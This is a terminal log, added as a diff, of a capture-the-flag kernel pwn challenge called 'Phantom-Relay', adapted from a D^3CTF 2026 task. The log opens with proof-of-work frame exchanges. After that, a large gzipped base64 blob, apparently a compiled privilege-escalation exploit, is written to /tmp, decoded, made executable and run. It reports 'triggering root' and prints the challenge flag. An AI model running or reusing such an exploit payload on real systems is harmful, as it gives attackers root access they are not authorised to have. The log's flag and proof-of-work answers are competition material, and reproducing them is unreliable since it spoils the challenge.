@@ -1,0 +1,140 @@
+Phantom-Relay | BURAQ isolated lab
+FRAME b9110b12dc85a7ad 7b505b44c502fb12e6fea0b439367f32
+Submit the recovered frame as hexadecimal:
+
+>>> 37d2fc7ece6e0f717ee43a8296e069a7
+Relay accepted. Starting isolated guest.
+Phantom-Relay | BURAQ isolated lab
+FRAME 4ebe9d2207b56dba 07ba497a212a219648cb20dac55cc346
+Submit the recovered frame as hexadecimal:
+
+>>> b67a6c63fc13e6bc34c028cc05c7da5d
+Relay accepted. Starting isolated guest.
+Phantom-Relay | BURAQ isolated lab
+FRAME 433b5390d5a3d2ee a11737494c6314a3b71a462deeaa821f
+Submit the recovered frame as hexadecimal:
+
+>>> 609995004aad326833a55bd597708556
+Relay accepted. Starting isolated guest.
+Phantom-Relay | BURAQ isolated lab
+FRAME f7e5141434e66501 3e35e3be801cc226847441a6e0e00124
+Submit the recovered frame as hexadecimal:
+
+>>> 36fc289d156235744e62f5094472ebcf
+Relay accepted. Starting isolated guest.
+Phantom-Relay | BURAQ isolated lab
+FRAME 6f93db381e9815b7 87a7d55b7f792c09e59436e8e1ccc228
+Submit the recovered frame as hexadecimal:
+
+>>> 95ef4576109142d9b12f466fc50cc005
+Relay accepted. Starting isolated guest.
+Instance busy; reconnect later.
+BURAQ // PWN
+Phantom-Relay
+Restricted guest session. Recover the instance flag.
+Adapted from D^3CTF 2026 d3kbus; original author: arttnba3 / L-team x El3ctronic x D^3CTF.
+
+Boot took 101.44 seconds
+
+sh: can't access tty; job control turned off
+~ $ 
+>>> 
+id
+
+~ $ id
+uid=1000(ctf) gid=1000(ctf) groups=1000(ctf)
+~ $ 
+>>> cat > /tmp/e.b64 <<'EOF'
+cat > /tmp/e
+>>> H4sIAO3GEmsC/+1aW2wUVRg+s5d2gc3MljSxKsEhjklN6rZDwRS5uFNm4aB9QFqgiSDZdreXWFqy
+.b64 <<'EOF'
+> H4sIAO3GEmsC/+1aW2wUVRg+s5d2gc3MljSxKsEhjklN6rZDwRS5uFNm4aB9QFqgiSDZdreXWFq
+>>> nZLFkEjdLuG0rPBQEx6MMT4RMZEQYrZLgZVia0002CbYBOMtCgPFSmhSSFHG/5yZXbcbYnzwRTNf
+y
+> 
+>>> 0jn//f/PZWbnnM6bwbpNDo5DWTjQBkS5/tIA4wOW/OSKnAnIapALrkXIzWxdKB+BBa1ohc62yGc2
+nZLFkEjdLuG0rPBQEx6MMT4RMZEQYrZLgZVia0002CbYBOMtCgPFSmhSSFHG/5yZXbcbYnzwRTNf
+0jn//f/PZWbnnM6bwbpNDo5DWTjQBkS5/tIA4wOW/OSKnAnIapALrkXIzWxdKB+BBa1ohc62yGc2
+> 
+>>> lHXn8cgXWNBWuNGCNt+P5RMtuRhY0DZaeRoL8r3yixYuQv8cPmTDhg0bNmzYsGHDhg0bNmz8fyBn
+0jn//f/PZWbnnM6bwbpNDo5DWTjQBkS5/tIA4wOW/OSKnAnIapALrkXIzWxdKB+BBa1ohc62yGc2
+> 
+>>> +r1FR7zF2MjgNZd67o7IEykDIHzifUz+fMgDJmQ0/gN3b+rrmWdia+feku8Y4z23sXEJx+cDPVP3
+lHXn8cgXWNBWuNGCNt+P5RMtuRhY0DZaeRoL8r3yixYuQv8cPmTDhg0bNmzYsGHDhg0bNmz8fyBn
+> +
+>>> rozUB+WJoJwJyuMXHWCeFuCSottvnFx9HhjBLc+l1gF/kQnJXcE9/VDZKWcUYpB5ZcfQUhD3/mSA
+r1FR7zF2MjgNZd67o7IEykDIHzifUz+fMgDJmQ0/gN3b+rrmWdia+feku8Y4z23sXEJx+cDPVP3
+> rozUB+W
+>>> KURStsdv+cxwSsP2etx7u81BQx2UVhJNcs1+KGcoEx5TpQpaXQsQVQ4EV7WzKVRNWSyisT7pLChD
+JoJwJyuMXHWCeFuCSottvnFx9HhjBLc+l1gF/kQnJXcE9/VDZKWcUYpB5ZcfQUhD3/mSA
+> 
+>>> UU1rAToFdBWiVBooJxTx5dBioGZPsYY0SPswmcHJYekosBCio4hpzVwvDT1BOZZ5WBoG2nIGQ62U
+KURStsdv+cxwSsP2etx7u81BQx2UVhJNcs1+KGcoEx5TpQpaXQsQVQ4EV7WzKVRNWSyisT7pLChD
+> 
+>>> 9tbBerv+Yx7RzIPWOQWo6+hBAgbZZUtGBqVv2SjcAuEUUNRfcONE5oBbP/PQMLaQyzjZIFXkBvUC
+UU1rAToFdBWiVBooJxTx5dBioGZPsYY0SPswmcHJYekosBCio4hpzVwvDT1BOZZ5WBoG2nIGQ62U
+> 
+>>> FyrLpOh5RB25wSxjV/GAKq3DvaMchKfWYUz6WOmYqFKYGZuWH+HkIFPkyU5ky/Xy1GEGagEFGQGd
+9tbBerv+Yx7RzIPWOQWo6+hBAgbZZUtGBqVv2SjcAuEUUNRfcONE5oBbP/PQMLaQyzjZIFXkBvUC
+> FyrLpOh5RB25wSxjV/GAKq3DvaMchKfWYUz6WOmYqFKYGZuWH+Hk
+>>> cCQGcx9M7ryTKmHRvk/7mK0mLQOb+H2fkNgBFpC+BifPsjFOVzGLYelnWiKka+No+66kQ6ucZ53u
+IFPkyU5ky/Xy1GEGagEFGQGd
+> 
+>>> Y6OmH/vDMP4KSH1KQa3HQCxnhkQrDvWfPUUpGsESa5Jn9lSanvzI41TlAhWpkzz6WnDOZtdfBIZ8
+cCQGcx9M7ryTKmHRvk/7mK0mLQOb+H2fkNgBFpC+BifPsjFOVzGLYelnWiKka+No+66kQ6ucZ53u
+> Y6OmH/vDM
+>>> ppJPg+QmM1Ymf6R1SpwZmnqp5CjjdS7f0w3M0FM0vK6SGfLF5PXEqLZCGVjVn5jTPPKdYLV3YLqE
+P4KSH1KQa3HQCxnhkQrDvWfPUUpGsESa5Jn9lSanvzI41TlAhWpkzz6WnDOZtdfBIZ8
+> 
+>>> 9A22mSEGaW3TRTh+k+v+SjEySvy+2HMYxsUlT7A4MHmwrLzyhKyzdT95IzGmlSoDpf2JCaGvBGZa
+ppJPg+QmM1Ymf6R1SpwZmnqp5CjjdS7f0w3M0FM0vK6SGfLF5PXEqLZCGVjVn5jTPPKdYLV3YLqE
+> 9A22mSEG
+>>> vhKsdg2c4ViMa30TWrEKs+eddgbpQtMkL+sBWwe5Lut1vxsGNWvAzQelVdRMBXN2u6VFc4qhEiFx
+aW3TRTh+k+v+SjEySvy+2HMYxsUlT7A4MHmwrLzyhKyzdT95IzGmlSoDpf2JCaGvBGZa
+> vhK
+>>> mnaOmihpugRT5XQUYUH60PvLYV6/o6vGB8brqVZI9NIp+BVy4eZh6RAbcWvUiJ5Ws3FVIdEIhimn
+sdg2c4ViMa30TWrEKs+eddgbpQtMkL+sBWwe5Lut1vxsGNWvAzQelVdRMBXN2u6VFc4qhEiFx
+> mna
+>>> uTaya8fkwfEkM8yxh/JZKMWizWXce5ne16/uVnYpu5XXlD0j9enV5jNjfAnMwjUcvx2gN9+iUVXy
+OmihpugRT5XQUYUH60PvLYV6/o6vGB8brqVZI9NIp+BVy4eZh6RAbcWvUiJ5Ws3FVIdEIhimn
+> 
+>>> zOsNDwyD3tsbjh+HTi/zUJWLDZC+BlQD8GhInttF+xYfcenvgQjHH9T0TLKRyd1LmIxBghpIkF7G
+uTaya8fkwfEkM8yxh/JZKMWizWXce5ne16/uVnYpu5XXlD0j9enV5jNjfAnMwjUcvx2gN9+iUVXy
+> zOsNDwyD3tsbjh+HTi/zUJWLDZC+Bl
+>>> ipONVCfrzENM5gX3hUWMGUttMEtfx9hvMLlKn1n2r4UNGzZs2LBhw4aN/zoqw5H9leHq15t6ulFl
+QD8GhInttF+xYfcenvgQjHH9T0TLKRyd1LmIxBghpIkF7G
+> 
+>>> U3tnJRAHmrpiWX0ktq+jq10TW0LtHZHwYrQvpDW3RcJrRS3a3toaibZ3torRri7N7/cvfvT5wlZ8
+ipONVCfrzENM5gX3hUWMGUttMEtfx9hvMLlKn1n2r4UNGzZs2LBhw4aN/zoqw5H9leHq15t6ulFl
+> U3tn
+>>> rrKlI9QKTD0mN+S50w7BDe/h5Hqa7ojlDHCX2BaJvatbL9qllj/3xjbExXzck95iz3HO/L88fXXH
+JRAHmrpiWX0ktq+jq10TW0LtHZHwYrQvpDW3RcJrRS3a3toaibZ3torRri7N7/cvfvT5wlZ8
+> 
+>>> vxlGiWXjY7t7eM0H2UpLRv3pvqUZZHRfgRTeF6cHCUDugr9DIF9Ktw+1vO+YYwtf9rZzKy8mXS/z
+rrKlI9QKTD0mN+S50w7BDe/h5Hqa7ojlDHCX2BaJvatbL9qllj/3xjbExXzck95iz3HO/L88fXXH
+> 
+>>> 5UfdCl91uEjha+LFm/n33c4pJ18DIoUvr+XFWr4MXGp5D0Jl4E63PJtmDeODXI5t/FYgN2/c+IJY
+vxlGiWXjY7t7eM0H2UpLRv3pvqUZZHRfgRTeF6cHCUDugr9DIF9Ktw+1vO+YYwtf9rZzKy8mXS/z
+> 
+>>> rkaa2kOdovy8f6W/6jn5WYtCyN/d1q1FtVAT8muRmIb80a5wSAshf6RtT0s0tDeC/M1de/dGOrV/
+5UfdCl91uEjha+LFm/n33c4pJ18DIoUvr+XFWr4MXGp5D0Jl4E63PJtmDeODXI5t/FYgN2/c+IJY
+> rkaa
+>>> aZ6XWOcPuW8gct9bmE3uO4vsuBf4l1gyR1aQ++7CbN4psBcL+McL/E9Y/icsw0yBvaeAf9ryryqQ
+2kOdovy8f6W/6jn5WYtCyN/d1q1FtVAT8muRmIb80a5wSAshf6RtT0s0tDeC/M1de/dGOrV/
+> aZ6
+>>> N1rfpSxHj64/v3U+Ylz2W/4V6O/7/yd3z+jdKCMAAA==
+XWOcPuW8gct9bmE3uO4vsuBf4l1gyR1aQ++7CbN4psBcL+McL/E9Y/icsw0yBvaeAf9ryryqQ
+> 
+>>> EOF
+N1rfpSxHj64/v3U+Ylz2W/4V6O/7/yd3z+jdKCMAAA==
+> EOF
+~ $ 
+>>> base64 -d /tmp/e.b64 | gunzip > /tmp/e; chmod +x /tmp/e; md5sum /tmp/e
+base64 -d /tmp/e.b64 | gunzip > /tmp/e; chmod +x /tmp/e; md5sum /tmp/e
+6733cab113645f8edec59a17a95477b1  /tmp/e
+~ $ 
+>>> /tmp/e
+/tmp/e
+patched; triggering root...
+Killed
+TAS{2ABBF7793B92A8655FE5540B922705BDF1397B2FAE2AC246C14A349C4384EB63}
